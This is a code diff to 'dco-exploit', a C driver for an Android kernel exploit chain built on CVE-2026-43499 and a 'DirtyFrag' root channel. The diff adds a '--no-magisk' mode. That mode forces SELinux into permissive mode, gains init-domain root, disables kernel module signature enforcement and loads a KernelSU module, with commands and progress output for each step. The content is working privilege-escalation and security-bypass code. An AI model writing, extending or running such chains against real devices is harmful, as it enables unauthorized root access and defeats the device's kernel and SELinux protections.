@@ -35,7 +35,10 @@
  * "cd %s" / WORKDIR "/file" below working unchanged and path-independent. */
 #define WORKDIR "."
 
-static int g_permissive = 0, g_sigoff = 0, g_full = 0, g_bakasu = 0;
+static int g_permissive = 0, g_sigoff = 0, g_full = 0, g_bakasu = 0, g_nomagisk = 0;
+/* Absolute dir holding this ELF (resolved once in main after chdir). Passed to
+ * bakasu_insmod.sh so it cd's to the staged artifacts regardless of workdir. */
+static char g_workdir_abs[4096] = "/data/local/tmp/dco-exploit";
 
 static void usage(const char *p)
 {
@@ -48,6 +51,8 @@ static void usage(const char *p)
         "                           above)\n"
         "  --full-bakasu            full chain + atomic sigoff + insmod embedded\n"
         "                           BakaSU/KernelSU ko, then `su -c 'magisk --stop'`\n"
+        "  --no-magisk              EXperimental: full chain but skip magiskd; run\n"
+        "                           bakasu_insmod.sh via @dfks init root directly\n"
         "  -h, --help               this help\n", p);
 }
 
@@ -60,6 +65,7 @@ static int parse_args(int argc, char **argv)
         else if (!strcmp(argv[i], "--disable-sig-enforcing")) g_sigoff = 1;
         else if (!strcmp(argv[i], "--full-magiskd")) g_full = 1;
         else if (!strcmp(argv[i], "--full-bakasu")) g_bakasu = 1;
+        else if (!strcmp(argv[i], "--no-magisk")) g_nomagisk = 1;
         else if (!strcmp(argv[i], "-h") || !strcmp(argv[i], "--help")) {
             usage(argv[0]); return -1;
         } else {
@@ -69,7 +75,7 @@ static int parse_args(int argc, char **argv)
     }
     /* The full chains perform permissive/sigoff internally; firing them
      * twice is harmful, so discard the single-step flags when both present. */
-    if (g_full || g_bakasu) {
+    if (g_full || g_bakasu || g_nomagisk) {
         if (g_permissive || g_sigoff)
             fprintf(stderr,
                 "[*] --full-* implies permissive + internal sigoff; "
@@ -85,10 +91,11 @@ static void banner(void)
         "\n=== dco-exploit (CVE-2026-43499 chain) ===\n"
         "    43499 + DirtyFrag + Magisk-live + BakaSU-LKM\n"
         "    mode: %s\n\n",
-        g_bakasu ? "full-bakasu" :
+        g_nomagisk ? "no-magisk" :
+        (g_bakasu ? "full-bakasu" :
         (g_full ? "full-magiskd" :
         (g_permissive ? "permissive-selinux" :
-        (g_sigoff ? "disable-sig-enforcing" : "none"))));
+        (g_sigoff ? "disable-sig-enforcing" : "none")))));
 }
 
 /* Run a shell command via /system/bin/sh -c, inherit stdio. */
@@ -344,6 +351,73 @@ static int run_full_magiskd_chain(void)
 }
 
 /*
+ * --no-magisk experimental chain. Hypothesis: @dfks is an init-domain root
+ * channel, so it can run bakasu_insmod.sh directly. That script only needs
+ * root (LIO_SIGOFF write prim + libksud insmod) - it does not call `su` or
+ * otherwise depend on magiskd. Skip the whole Magisk live install + grant and
+ * test whether the ko loads purely through the DirtyFrag root channel.
+ *
+ * Flow: permissive -> DirtyFrag init root -> verify channel -> run
+ * bakasu_insmod.sh via kgsh4 init root -> verify kernelsu in /proc/modules.
+ */
+static int run_no_magisk_chain(void)
+{
+    int rc;
+    char cmd[2048];
+    const char *boot0 = get_bootid();
+
+    fprintf(stderr, "[*] no-magisk chain: step 1/4 SELinux permissive\n");
+    if (get_enforce() != 0) {
+        if (run_43499(0) < 0) {
+            fprintf(stderr, "[-] failed to get permissive; aborting\n");
+            return 1;
+        }
+    } else {
+        fprintf(stderr, "[*] already permissive, skip\n");
+    }
+
+    fprintf(stderr, "[*] no-magisk chain: step 2/4 DirtyFrag init root\n");
+    if (dfks_alive()) {
+        fprintf(stderr, "[*] @dfks root channel already live, skip DirtyFrag\n");
+    } else if (run_dirtyfrag() < 0) {
+        fprintf(stderr, "[-] DirtyFrag failed; aborting\n");
+        return 1;
+    }
+
+    fprintf(stderr, "[*] no-magisk chain: step 3/4 verify root channel\n");
+    if (kgsh_exec("0 /system/bin/id") != 0) {
+        fprintf(stderr, "[-] @dfks root channel not responding\n");
+        return 1;
+    }
+    run_sh("cd " WORKDIR " && ./kgsh4 0 /system/bin/id 2>&1");
+
+    fprintf(stderr, "[+] no-magisk: step 4/4 atomic sigoff + insmod ko via @dfks\n");
+    /* Run the SAME insmod script, but through the init-domain root channel
+     * instead of `su -c`. Workdir is passed explicitly so the script cd's to
+     * the staged artifacts even though the server shell starts at a different
+     * cwd. */
+    snprintf(cmd, sizeof(cmd),
+        "0 /system/bin/sh %s/bakasu_insmod.sh %s", g_workdir_abs, g_workdir_abs);
+    rc = kgsh_exec(cmd);
+    fprintf(stderr, "[*] no-magisk: bakasu_insmod.sh via @dfks rc=%d\n", rc);
+
+    if (strcmp(get_bootid(), boot0)) {
+        fprintf(stderr, "[-] no-magisk: reboot occurred during sigoff/insmod\n");
+        return 1;
+    }
+    if (run_sh("grep -qi kernelsu /proc/modules 2>/dev/null") != 0) {
+        fprintf(stderr, "[-] no-magisk: kernelsu not present in /proc/modules\n");
+        return 1;
+    }
+    fprintf(stderr, "[+] no-magisk: kernelsu module live:\n");
+    run_sh("grep -i kernelsu /proc/modules 2>&1");
+    run_sh("cd " WORKDIR " && ./libksud.so debug version 2>&1");
+    run_sh("cd " WORKDIR " && ./libksud.so debug info 2>&1");
+    fprintf(stderr, "[+] no-magisk: DONE. KernelSU ko loaded without magiskd.\n");
+    return 0;
+}
+
+/*
  * --full-bakasu step 5/6.
  *
  * The kernel resets sig_enforce within seconds, so the ko must be inserted
@@ -404,7 +478,9 @@ int main(int argc, char **argv)
                 fprintf(stderr, "[!] chdir(%s) failed: %s\n", exe, strerror(errno));
         }
     }
-    fprintf(stderr, "[*] workdir=%s\n", getcwd(exe, sizeof(exe)) ? exe : "?");
+    if (getcwd(g_workdir_abs, sizeof(g_workdir_abs)) == NULL)
+        snprintf(g_workdir_abs, sizeof(g_workdir_abs), "%s", ".");
+    fprintf(stderr, "[*] workdir=%s\n", g_workdir_abs);
 
     if (parse_args(argc, argv) < 0) return 2;
     banner();
@@ -418,6 +494,11 @@ int main(int argc, char **argv)
 
     if (g_permissive || g_sigoff) {
         return run_43499(g_sigoff);
+    }
+
+    if (g_nomagisk) {
+        rc = run_no_magisk_chain();
+        return rc;
     }
 
     /* full-magiskd and full-bakasu share the same front half. */
